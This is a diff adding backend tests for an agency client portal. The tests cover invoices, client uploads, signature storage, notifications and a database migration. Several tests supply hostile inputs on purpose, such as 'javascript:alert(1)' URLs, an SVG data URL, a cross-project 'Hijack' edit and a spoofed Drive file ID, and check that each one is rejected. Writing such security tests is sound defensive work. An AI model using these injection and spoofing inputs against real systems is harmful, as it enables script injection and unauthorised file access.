+  invUnpaid = callPost({
+    action: 'adminSaveInvoice',
+    adminToken,
+    notifyClient: true,
+    invoice: {
+      project_id: convRes.project_id,
+      title: 'DP 50%',
+      issue_date: new Date('2026-12-07T00:00:00Z'),
+      due_date: '2026-12-14',
+      status: 'UNPAID',
+      discount: 99999999,
+      items: [{ description: 'DP 50%', qty: 1, unit_price: 3000000 }],
+      payment_info: { bank: 'BCA', account_no: '88776655', holder_name: 'Karsa Studio' }
+    }
+  });
+  assert.strictEqual(invUnpaid.ok, true);
+  assert.strictEqual(invUnpaid.grand_total, 0);
+
+  invUnpaid = callPost({
+    action: 'adminSaveInvoice',
+    adminToken,
+    notifyClient: true,
+    invoice: {
+      invoice_no: invUnpaid.invoice_no,
+      project_id: convRes.project_id,
+      title: 'DP 50% Final',
+      status: 'UNPAID',
+      discount: 0,
+      tax_pct: 10,
+      items: [{ description: 'DP 50%', qty: 1, unit_price: 3000000 }],
+      payment_info: { bank: 'BCA', account_no: '88776655', holder_name: 'Karsa Studio' }
+    }
+  });
+  assert.strictEqual(invUnpaid.grand_total, 3300000);
+});
+
+test('37. adminSaveInvoice rejects cross-project edit & adminDeleteInvoice never reuses ID', () => {
+  const crossEdit = callPost({
+    action: 'adminSaveInvoice',
+    adminToken,
+    invoice: { invoice_no: invUnpaid.invoice_no, project_id: 'PRJ-SAAS-TEST', title: 'Hijack', items: [{ description: 'X', qty: 1, unit_price: 100 }] }
+  });
+  assert.strictEqual(crossEdit.ok, false);
+
+  invDraft = callPost({
+    action: 'adminSaveInvoice',
+    adminToken,
+    invoice: { project_id: convRes.project_id, title: 'Draft', status: 'DRAFT', items: [{ description: 'Pelunasan', qty: 1, unit_price: 3000000 }] }
+  });
+  const delInv = callPost({ action: 'adminDeleteInvoice', adminToken, invoiceNo: invDraft.invoice_no });
+  assert.strictEqual(delInv.ok, true);
+
+  const nextInv = callPost({
+    action: 'adminSaveInvoice',
+    adminToken,
+    invoice: { project_id: convRes.project_id, title: 'Termin 2', status: 'DRAFT', items: [{ description: 'Pelunasan', qty: 1, unit_price: 3000000 }] }
+  });
+  assert.notStrictEqual(nextInv.invoice_no, invDraft.invoice_no);
+  invDraft = nextInv;
+});
+
+let proofAsset;
+test('38. uploadClientAsset enforces category RBAC & keeps client Drive URLs private', () => {
+  const badCat = callPost({
+    action: 'uploadClientAsset',
+    clientToken,
+    category: 'deliverable',
+    fileName: 'final.pdf',
+    mimeType: 'application/pdf',
+    base64Data: PDF_B64
+  });
+  assert.strictEqual(badCat.ok, false);
+
+  proofAsset = callPost({
+    action: 'uploadClientAsset',
+    clientToken,
+    category: 'payment_proof',
+    fileName: 'bukti-dp.png',
+    mimeType: 'image/png',
+    base64Data: PNG_B64
+  });
+  assert.strictEqual(proofAsset.ok, true);
+  assert.strictEqual(proofAsset.file_url, undefined);
+
+  const adminDeliv = callPost({
+    action: 'uploadClientAsset',
+    adminToken,
+    projectId: convRes.project_id,
+    category: 'deliverable',
+    fileName: 'handover.pdf',
+    mimeType: 'application/pdf',
+    base64Data: PDF_B64
+  });
+  assert.strictEqual(adminDeliv.ok, true);
+  assert(adminDeliv.view_url, 'Admin upload receives Drive view_url');
+});
+
+test('39. submitInvoicePayment transitions UNPAID->VERIFYING, masks proof in getPortalState, & clears paid_at on VOID', () => {
+  assert.strictEqual(callPost({ action: 'submitInvoicePayment', clientToken, invoiceNo: invDraft.invoice_no, paymentProofAssetId: proofAsset.asset_id }).ok, false);
+  assert.strictEqual(callPost({ action: 'submitInvoicePayment', clientToken, invoiceNo: invUnpaid.invoice_no, paymentProofUrl: 'javascript:alert(1)' }).ok, false);
+
+  const payOk = callPost({
+    action: 'submitInvoicePayment',
+    clientToken,
+    invoiceNo: invUnpaid.invoice_no,
+    paymentProofAssetId: proofAsset.asset_id,
+    clientNote: 'Sudah transfer'
+  });
+  assert.strictEqual(payOk.ok, true);
+  assert.strictEqual(payOk.status, 'VERIFYING');
+
+  const portal = callPost({ action: 'getPortalState', clientToken, page: 'invoice' });
+  assert.strictEqual(portal.invoices.length, 1);
+  assert.strictEqual(portal.invoices[0].grand_total, 3300000);
+  assert.strictEqual(portal.invoices[0].has_payment_proof, true);
+  assert.strictEqual(portal.invoices[0].payment_proof_url, '');
+  assert.strictEqual(portal.assets[0].file_url, undefined);
+
+  callPost({ action: 'adminSaveInvoice', adminToken, invoice: { invoice_no: invUnpaid.invoice_no, project_id: convRes.project_id, title: 'DP 50%', status: 'PAID', items: [{ description: 'DP', qty: 1, unit_price: 3300000 }] } });
+  assert.strictEqual(callPost({ action: 'submitInvoicePayment', clientToken, invoiceNo: invUnpaid.invoice_no, paymentProofAssetId: proofAsset.asset_id }).ok, false);
+
+  callPost({ action: 'adminSaveInvoice', adminToken, invoice: { invoice_no: invUnpaid.invoice_no, project_id: convRes.project_id, title: 'DP 50%', status: 'VOID', items: [{ description: 'DP', qty: 1, unit_price: 3300000 }] } });
+  const invRow = sheets.Invoices._data.find(r => r[0] === invUnpaid.invoice_no);
+  assert.strictEqual(invRow[15], '');
+});
+
+// 40-43: Submission, Signature Inline/Drive Offload, Review Sync & Cell Limit
+let subSmall;
+let subBig;
+test('40. saveSubmission keeps inline signature <= 40,000 chars & syncs REVISION_NEEDED on DRAFT', () => {
+  subSmall = callPost({
+    action: 'saveSubmission',
+    clientToken,
+    pageKey: 'proposal',
+    mode: 'SUBMIT',
+    summaryText: 'Setuju SOW',
+    signatureName: 'Andi',
+    payload: { agreed: true, signatureDataUrl: 'data:image/png;base64,' + PNG_B64 }
+  });
+  assert.strictEqual(subSmall.ok, true);
+  assert.strictEqual(subSmall.signature_stored_in_drive, false);
+
+  const revNeed = callPost({
+    action: 'adminSetPageReview',
+    adminToken,
+    projectId: convRes.project_id,
+    pageKey: 'proposal',
+    submissionId: subSmall.submission_id,
+    reviewStatus: 'REVISION_NEEDED',
+    reviewNote: 'Lengkapi nama jabatan'
+  });
+  assert.strictEqual(revNeed.ok, true);
+
+  const draftAfterRev = callPost({
+    action: 'saveSubmission',
+    clientToken,
+    pageKey: 'proposal',
+    mode: 'DRAFT',
+    payload: { agreed: true, note: 'drafting' }
+  });
+  assert.strictEqual(draftAfterRev.review_status, 'REVISION_NEEDED');
+});
+
+test('41. saveSubmission offloads >40,000 char signature to private Drive & masks URL for client', () => {
+  const bigPad = 'A'.repeat(40500);
+  const bigPng = 'data:image/png;base64,' + PNG_B64;
+  subBig = callPost({
+    action: 'saveSubmission',
+    clientToken,
+    pageKey: 'proposal',
+    mode: 'SUBMIT',
+    summaryText: 'Setuju SOW v2',
+    payload: { notes: bigPad, signatureDataUrl: bigPng }
+  });
+  assert.strictEqual(subBig.ok, true);
+  assert.strictEqual(subBig.signature_stored_in_drive, true);
+
+  const portal = callPost({ action: 'getPortalState', clientToken, page: 'proposal' });
+  assert.strictEqual(portal.latest_states.proposal.payload.signatureStoredInDrive, true);
+  assert.strictEqual(portal.latest_states.proposal.payload.signatureDataUrl, undefined);
+});
+
+test('42. adminGetSubmissionDetail returns signature_preview_data_url & adminSetPageReview locks APPROVED', () => {
+  const detail = callPost({ action: 'adminGetSubmissionDetail', adminToken, submissionId: subBig.submission_id });
+  assert.strictEqual(detail.ok, true);
+  assert(detail.submission.signature_preview_data_url.startsWith('data:image/png;base64,'));
+
+  const badRev = callPost({
+    action: 'adminSetPageReview',
+    adminToken,
+    projectId: 'PRJ-SAAS-TEST',
+    pageKey: 'proposal',
+    submissionId: subBig.submission_id,
+    reviewStatus: 'APPROVED'
+  });
+  assert.strictEqual(badRev.ok, false);
+
+  const appRes = callPost({
+    action: 'adminSetPageReview',
+    adminToken,
+    projectId: convRes.project_id,
+    pageKey: 'proposal',
+    submissionId: subBig.submission_id,
+    reviewStatus: 'APPROVED',
+    reviewNote: 'Siap lanjut DP',
+    notifyClient: true
+  });
+  assert.strictEqual(appRes.ok, true);
+
+  const lockedSub = callPost({
+    action: 'saveSubmission',
+    clientToken,
+    pageKey: 'proposal',
+    mode: 'SUBMIT',
+    payload: { agreed: false }
+  });
+  assert.strictEqual(lockedSub.ok, false);
+});
+
+test('43. saveSubmission rejects payload exceeding 48,000 cell limit cleanly', () => {
+  const tooBig = callPost({
+    action: 'saveSubmission',
+    clientToken,
+    pageKey: 'data',
+    mode: 'DRAFT',
+    payload: { text: 'X'.repeat(48500) }
+  });
+  assert.strictEqual(tooBig.ok, false);
+  assert.strictEqual(tooBig.error_code, 'VALIDATION');
+});
+
+// 44-45: Notifications & Non-destructive Migration
+test('44. adminTestNotification triggers email & Telegram fetch', () => {
+  const tgBefore = sentTelegram.length;
+  const resTg = callPost({ action: 'adminTestNotification', adminToken, channel: 'telegram' });
+  assert.strictEqual(resTg.ok, true);
+  assert.strictEqual(sentTelegram.length, tgBefore + 1);
+  assert(sentTelegram[sentTelegram.length - 1].url.includes('123456:SECRET_TOKEN'));
+
+  const resEm = callPost({ action: 'adminTestNotification', adminToken, channel: 'email' });
+  assert.strictEqual(resEm.ok, true);
+  assert.strictEqual(resEm.status, 'SENT');
+});
+
+test('45. Non-destructive setupAgencyHubDatabase migration & right-side ensureSheet_ columns', () => {
+  sheets.Projects._data.push([
+    'PRJ-LEGACY-01', '', 'COMPANY_PROFILE', 'Legacy Client', 'old@client.id',
+    '998877', 'TRUE', '{}', '{}', '{}', '{}', '{}', '', '2026-01-01 10:00:00'
+  ]);
+  const legacyRowIdx = sheets.Projects._data.length - 1;
+  sheets.Settings._data.push(['ADMIN_PIN', '123456', 'old pin']);
+  sheets.Settings._data.push(['CUSTOM_AGENCY_KEY', 'KEEP_ME', 'custom']);
+
+  const migRes = ctx.setupAgencyHubDatabase();
+  assert.strictEqual(migRes.ok, true);
+
+  const migProj = sheets.Projects._data[legacyRowIdx];
+  assert.strictEqual(migProj[5], '', 'Plaintext access_pin must be cleared');
+  assert.strictEqual(migProj[14].length, 32, 'access_token must be generated');
+  assert(migProj[15] && migProj[16], 'access_pin_salt & hash must be populated');
+
+  const customRow = sheets.Settings._data.find(r => r[0] === 'CUSTOM_AGENCY_KEY');
+  assert.strictEqual(customRow[1], 'KEEP_ME');
+  const oldPinRow = sheets.Settings._data.find(r => r[0] === 'ADMIN_PIN');
+  assert.strictEqual(oldPinRow[1], '[PINDAHKAN_KE_SCRIPT_PROPERTIES]');
+
+  const verLegacy = callPost({ action: 'verifyClientPin', accessToken: migProj[14], clientPin: '998877' });
+  assert.strictEqual(verLegacy.ok, true);
+
+  const testSheet = ctx.ensureSheet_(ssObj, 'Projects', sheets.Projects._data[0].concat(['new_future_col']));
+  const hdrs = testSheet._data[0];
+  assert.strictEqual(hdrs[hdrs.length - 1], 'new_future_col');
+  assert(testSheet._data.length > 2, 'Existing rows preserved');
+});
+
+test('46. saveSubmission rejects invalid <=40k signatureDataUrl & blocks signatureDriveFileId spoofing', () => {
+  const svgSig = callPost({
+    action: 'saveSubmission',
+    clientToken,
+    pageKey: 'revisi',
+    mode: 'DRAFT',
+    payload: { signatureDataUrl: 'data:image/svg+xml;base64,' + Buffer.from('<svg/>').toString('base64') }
+  });
+  assert.strictEqual(svgSig.ok, false);
+
+  const jsSig = callPost({
+    action: 'saveSubmission',
+    clientToken,
+    pageKey: 'revisi',
+    mode: 'DRAFT',
+    payload: { signatureDataUrl: 'javascript:alert(1)' }
+  });
+  assert.strictEqual(jsSig.ok, false);
+
+  // Attempt spoofing signatureDriveFileId to steal an arbitrary file ID
+  const spoofSig = callPost({
+    action: 'saveSubmission',
+    clientToken,
+    pageKey: 'revisi',
+    mode: 'SUBMIT',
+    summaryText: 'Spoof test',
+    payload: { signatureStoredInDrive: true, signatureDriveFileId: uploadedAtt.drive_file_id }
+  });
+  assert.strictEqual(spoofSig.ok, true);
+  assert.strictEqual(spoofSig.signature_stored_in_drive, false);
+
+  const det = callPost({ action: 'adminGetSubmissionDetail', adminToken, submissionId: spoofSig.submission_id });
+  assert.strictEqual(det.ok, true);
+  const parsedDet = JSON.parse(det.submission.payload_json);
+  assert.strictEqual(parsedDet.signatureDriveFileId, undefined);
+  assert.strictEqual(parsedDet.signatureStoredInDrive, undefined);
+  assert.strictEqual(det.submission.signature_preview_data_url, '');
+});
+
+assert(passed >= 40, 'At least 40 backend tests must execute');
+console.log('ALL_' + passed + '_BACKEND_TESTS: PASSED');
